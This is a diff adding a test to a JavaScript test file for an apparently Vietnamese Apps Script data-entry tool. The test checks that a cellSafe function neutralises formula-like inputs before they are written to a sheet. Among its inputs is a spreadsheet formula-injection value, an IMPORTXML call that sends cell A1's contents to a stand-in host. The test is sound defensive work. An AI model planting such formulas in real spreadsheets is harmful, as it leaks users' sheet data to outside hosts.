@@ -314,3 +314,11 @@ test('giọng nói: không dùng micro của trang (khung Apps Script chặn); c
   assert.match(html, /var val = normVal\(spoken\(el\.value, c\.kind\), c\.kind\);/, 'trang bảng');
   assert.strictEqual((html.match(/'Gõ chữ \/ đọc số \(🎤 bàn phím\)'/g) || []).length, 3);
 });
+
+test('apiSave: chữ có dạng công thức được ghi là chữ (thêm \'), số âm/dương và chữ thường giữ nguyên', () => {
+  const g = loadGs();
+  for (const v of ['=IMPORTXML("https://x.test/?"&A1,"//a")', '@A1', '+A1', '-A1+1', '=1+1']) assert.strictEqual(g.cellSafe(v), "'" + v, v);
+  for (const v of ['-5', '+1,25', '-0,3', '5000', 'Đạt', 'không đo', '', true, false]) assert.strictEqual(g.cellSafe(v), v, String(v));
+  const src = fs.readFileSync(path.join(DIR, 'NhapLieu.gs'), 'utf8');
+  assert.ok(/setValue\(cellSafe\(w\.val\)\)/.test(src), 'apiSave ghi qua cellSafe');
+});
